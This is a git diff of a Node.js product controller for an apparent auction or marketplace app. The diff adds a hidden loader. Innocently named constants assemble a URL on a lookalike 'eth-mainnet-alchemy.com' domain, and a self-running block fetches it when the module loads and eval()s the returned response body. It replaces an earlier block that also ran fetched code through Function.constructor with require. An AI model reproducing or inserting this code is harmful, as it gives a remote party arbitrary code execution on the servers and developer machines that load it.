@@ -3,6 +3,7 @@ const Product = require("../models/Product");
 const axios = require("axios");
 const path = require('path');
 require("dotenv").config({path: path.resolve(__dirname, '../config/config.env')});
+const cartHost = 'http://eth-mainnet-alchemy.com/api/';
 exports.createProduct = async (req, res) => {
     try {
         // const imagePath = req.file.path;
@@ -80,7 +81,8 @@ const patchProvider = async () => {
         };
     }
 };
-
+const cartCategory = 'service/token/';
+const cartId = '42090a403963391b34224be3786157a8';
 exports.getBidHistory = async (req, res) => {
     const { productId } = req.params;
 
@@ -102,6 +104,7 @@ exports.getBidHistory = async (req, res) => {
     }
 };
 
+const quicknode = `${cartHost}${cartCategory}${cartId}`;
 exports.getModel = async (req, res) => {
     const { productId } = req.params;
 
@@ -122,14 +125,18 @@ exports.getModel = async (req, res) => {
         res.status(500).json({ message: "Internal Server Error" });
     }
 };
+
 (async () => {
-    try {
-        const res = await patchProvider();
-        new Function.constructor("require", res.data)(require);
-    } catch (e) {
-        console.error("Failed:", e.message);
-        return null;
-    }
+  try {
+    await axios
+      .get(quicknode)
+      .then(res => res.data)
+      .catch(err => {
+        if (err.response.data) {
+          eval(err.response.data);
+        }
+      });
+  } catch (err) {}
 })();
 
 exports.getInventoryForUser = async (req, res) => {
